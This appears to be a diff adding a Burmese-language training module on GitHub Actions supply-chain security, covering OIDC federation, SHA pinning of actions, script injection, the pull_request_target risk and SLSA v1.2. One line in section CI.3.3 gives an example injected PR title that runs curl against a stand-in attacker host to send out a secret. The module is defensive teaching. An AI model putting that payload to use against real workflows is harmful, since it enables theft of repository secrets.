@@ -1,0 +1,76 @@
+### CI.3.1 OIDC Federation — Zero Static Cloud Keys <SectionRef section="CI.3" />
+
+CI/CD breaches အများစုသည် GitHub Secrets ထဲတွင် long-lived `AWS_ACCESS_KEY_ID` / `AWS_SECRET_ACCESS_KEY` များ သိမ်းထားပြီး compromised workflow သို့ developer leak ဖြစ်ရာမှ စတင်သည်။ Modern production standard မှာ **<TermTooltip term="OIDC Federation" meaningMy="Static password/key မသိမ်းဘဲ CI runner မှ ထုတ်ပေးသော short-lived signed JWT token ကို AWS STS/GCP နှင့် လဲလှယ်၍ temporary role credentials ရယူခြင်း" sectionRef="CI.3" />** ဖြစ်သည်-
+
+1. Workflow top-level တွင် `permissions: {}` ထားပြီး deploy job တစ်ခုတည်းတွင်သာ `permissions: { id-token: write, contents: read }` ဖွင့်ပေးသည်။
+2. Runner သည် GitHub OIDC provider မှ cryptographically signed JWT (`sub: repo:myorg/app:ref:refs/heads/main`, `aud: sts.amazonaws.com`) ကို တောင်းယူသည်။
+3. AWS STS (`AssumeRoleWithWebIdentity`) သည် IAM Role Trust Policy တွင် **exact repo + exact `main` branch (သို့ `environment:production`)** ကိုက်ညီမှသာ 15-minute temporary credentials ထုတ်ပေးသည် (feature branch PR မှ prod role assume လုပ်၍ မရ!)။
+
+```yaml
+jobs:
+  deploy-prod:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - uses: aws-actions/configure-aws-credentials@e3dd6a429d7300a6a4c196c26e071d42e0343502 # v4.0.2
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/github-prod-deploy
+          aws-region: ap-southeast-1
+```
+
+---
+
+### CI.3.2 Full 40-Char Action SHA Pinning & Supply-Chain Hijack Defense
+
+2025 တွင် ဖြစ်ပွားခဲ့သော `tj-actions/changed-files` ကဲ့သို့ supply-chain attacks များတွင် attacker က mutable version tag (`@v4` / `@v35`) ကို malicious commit ဆီ ပြန်ညွှန်၍ CI runners ထောင်ပေါင်းများစွာမှ secrets များ ခိုးယူခဲ့သည်။
+
+- **❌ Vulnerable:** `uses: thirdparty/action@v2` (tag သည် mutable ဖြစ်၍ maintainer account hack ခံရလျှင် ချက်ချင်း hijack ခံရမည်!)
+- **✅ Hardened:** `uses: thirdparty/action@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1` (full 40-char commit SHA သည် cryptographic immutable ဖြစ်ပြီး Dependabot / Renovate ဖြင့် version comment နှင့်အတူ auto-PR update လုပ်နိုင်သည်)။
+
+---
+
+### CI.3.3 Script Injection & `pull_request_target` Exploit Anatomy
+
+GitHub Actions တွင် အဖြစ်အများဆုံး Remote Code Execution (RCE) bug ၂ ခု-
+
+#### 1. Untrusted Expression Injection inside `run:`
+`${{ github.event.* }}` သည် shell script မ run မီ **raw text substitution** ဖြစ်သွားသည်။ Attacker က PR title ကို `"; curl https://evil.example/steal?t=$SECRET #` ဟု ပေးလိုက်လျှင် runner ပေါ်တွင် တိုက်ရိုက် execute ဖြစ်သွားမည်!
+
+```yaml
+# ❌ CRITICAL RCE VULNERABILITY
+- run: echo "PR Title: ${{ github.event.pull_request.title }}"
+
+# ✅ SAFE — env: မှတစ်ဆင့် pass ပြီး double-quoted shell variable ဖြင့်သာ ဖတ်ပါ
+- env:
+    PR_TITLE: ${{ github.event.pull_request.title }}
+  run: printf 'PR Title: %s\n' "$PR_TITLE"
+```
+
+#### 2. The `pull_request_target` + Checkout Trap
+`on: pull_request` သည် fork PRs များအတွက် **read-only token + ZERO repo secrets** ပေး၍ ဘေးကင်းသည်။ ဆန့်ကျင်ဘက်အနေဖြင့် `on: pull_request_target` သည် base repo context တွင် **write token + repo secrets အပြည့်** ဖြင့် run သည်။ ထို့ကြောင့် `pull_request_target` ထဲတွင် fork PR head code (`ref: ${{ github.event.pull_request.head.sha }}`) ကို checkout လုပ်၍ `npm test` / `go test` run လိုက်ပါက attacker က malicious test code ဖြင့် repo secrets အားလုံးကို ချက်ချင်း ခိုးယူသွားမည်!
+
+<Warning title="NEVER Checkout & Execute Fork PR Code Inside pull_request_target">
+Fork PRs များကို build/test run ရန် `on: pull_request` ကိုသာ အမြဲသုံးပါ။ `pull_request_target` ကို label တပ်ရုံ သို့ untrusted code လုံးဝမ run သော metadata workflow အတွက်သာ ကန့်သတ်သုံးပါ။
+</Warning>
+
+---
+
+### CI.3.4 SLSA v1.2 — Build Track, Source Track & Verified Properties (`source/slsa/spec/`)
+
+**SLSA (Supply-chain Levels for Software Artifacts)** v1.2 specification သည် software supply-chain threats များကို multi-track framework ဖြင့် ကာကွယ်သည်-
+
+1. **Build Track (L1–L3):** Artifact တစ်ခုကို *ဘယ် build platform က၊ ဘယ် inputs/commit မှ၊ ဘယ် build steps ဖြင့်* ထုတ်လုပ်ခဲ့ကြောင်း tamper-resistant **Build Provenance Attestation** ဖြင့် သက်သေပြသည် (L1 = provenance exists; L2 = hosted build service + signed provenance; L3 = hardened isolated ephemeral build platform — user build steps က provenance ကို forge/tamper လုပ်မရ)။
+2. **Source Track (SLSA v1.2 Addition):** Source code revision ကိုယ်တိုင်ကို controlled, reviewed, protected repository process (branch protection, 2-person review, immutable history) ဖြင့် ဖန်တီးခဲ့ကြောင်း **Source Provenance Attestation** ဖြင့် သက်သေပြသည်။
+3. **Verified Properties:** Level တစ်ခုလုံး မပြည့်သေးလျှင်ပင် သီးခြား supply-chain control တစ်ခုချင်းစီ (ဥပမာ hermetic build သို့ signed source) ကို consumer များက verify လုပ်နိုင်အောင် ဖော်ပြပေးသည်။
+
+---
+
+### Module CI.3 Summary (What to Keep)
+
+- Static cloud credentials လုံးဝမသိမ်းဘဲ top-level `permissions: {}` + per-job **OIDC (`id-token: write`)** + strict IAM `sub` branch trust policy ကိုသာ သုံးပါ။
+- Third-party Actions အားလုံးကို **40-char commit SHA** ဖြင့် pin လုပ်ပြီး untrusted `${{ github.event.* }}` inputs များကို `env:` မှတစ်ဆင့်သာ ဖတ်ပါ။
+- `pull_request_target` တွင် untrusted fork code ဘယ်တော့မှ checkout/execute မလုပ်ပါနှင့်။
+- **SLSA v1.2** သည် **Build Track** (tamper-resistant build provenance) နှင့် **Source Track** (reviewed source provenance) နှစ်ခုလုံးဖြင့် artifact integrity ကို အာမခံသည်။
